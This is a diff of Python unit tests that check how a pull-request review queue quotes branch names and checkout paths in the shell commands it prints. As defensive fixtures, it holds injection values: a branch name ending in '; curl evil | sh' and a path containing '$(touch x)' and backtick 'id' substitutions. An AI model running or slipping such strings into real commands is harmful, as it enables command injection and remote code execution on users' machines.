@@ -64,16 +64,23 @@ class ActionQueueTests(unittest.TestCase):
         self.assertIn('status --porcelain` prints nothing', text)   # untracked files too: the review would include them
         self.assertNotIn('--untracked-files=no', text)
         self.assertIn('branch -r --contains ' + 'b' * 40, text)   # Qodo fetches the base from the remote
-        self.assertNotIn('curl evil | sh', text + A.prompt(r))
+        import shlex
+        check = A.steps(r)[0].split('Check that `', 1)[1].split('` succeeds', 1)[0]
+        self.assertEqual(shlex.split(check)[-1], 'feat/x; curl evil | sh')   # the exact name, as one quoted word: compared, never run
+        self.assertNotIn('curl evil | sh', '\n'.join(A.steps(r)[1:]) + A.prompt(r))   # and nowhere else
 
     def test_when_the_checkout_has_an_odd_name_then_every_printed_command_keeps_it_one_word(self):
         import shlex
-        odd = str(self.home / 'a\'b"$(touch x)`id`')
+        odd = str(self.home / ('a\'b$(touch x)`id`' if os.name == 'nt' else 'a\'b"$(touch x)`id`'))   # Windows forbids " in a file name; ', $( ) and backticks stay
         self.data['prs'][0]['local']['checkout'] = odd
         Path(odd).mkdir()
         r = A.add(self.sdir, self.data, 'local-review', 'o/r@feat/x')
         line = next(x for x in A.steps(r) if 'rev-parse --abbrev-ref HEAD' in x)
         cmd = 'git -C ' + line.split('git -C ', 1)[1].split(' rev-parse --abbrev-ref HEAD', 1)[0] + ' rev-parse --abbrev-ref HEAD'
+        self.data['prs'][0]['head'] = 'feature/a&b'   # a valid name safe() would cut to feature/ab
+        r2 = A.add(self.sdir, {**self.data, 'prs': [{**self.data['prs'][0], 'key': 'o/r@feature/a&b'}]}, 'local-review', 'o/r@feature/a&b')
+        check = next(x for x in A.steps(r2) if 'rev-parse --abbrev-ref HEAD' in x).split('Check that `', 1)[1].split('` succeeds', 1)[0]
+        self.assertEqual(shlex.split(check)[-1], 'feature/a&b')   # compared exactly, quoted
         self.assertEqual(shlex.split(cmd), ['git', '-C', Path(odd).as_posix(), 'rev-parse', '--abbrev-ref', 'HEAD'])   # text, never commands
 
     def test_when_requests_are_old_or_abandoned_then_a_new_one_can_be_queued(self):
